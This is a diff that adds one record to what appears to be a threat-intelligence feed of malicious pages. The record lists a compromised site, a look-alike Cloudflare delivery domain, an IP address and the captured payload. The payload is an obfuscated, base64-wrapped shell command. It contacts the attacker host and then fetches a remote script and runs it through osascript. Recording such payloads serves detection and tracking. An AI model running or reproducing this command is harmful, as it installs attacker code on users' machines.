@@ -1853,5 +1853,20 @@
     ],
     "ReportId": "cmxf0gi2k00550omlgnmi6nag",
     "ScannedAt": "2026-12-08T18:06:29.509000+00:00"
+  },
+  {
+    "UrlDomain": "www.rolas.de",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "217.160.0.64"
+    ],
+    "Related": [],
+    "Payload": "_b60b=0fc4dffed1;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83NzMyZDc2MmJjNzkxZDkxNTZlYzA1MTA0NWMzMTcwN2Y2MjljYzc3ZTY3N2ZiYjlhOThmZWMyZTlkN2Q2OTdjJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxf3xvh900n40omld9fd4zdn",
+    "ScannedAt": "2026-12-08T19:43:58.900000+00:00"
   }
 ]
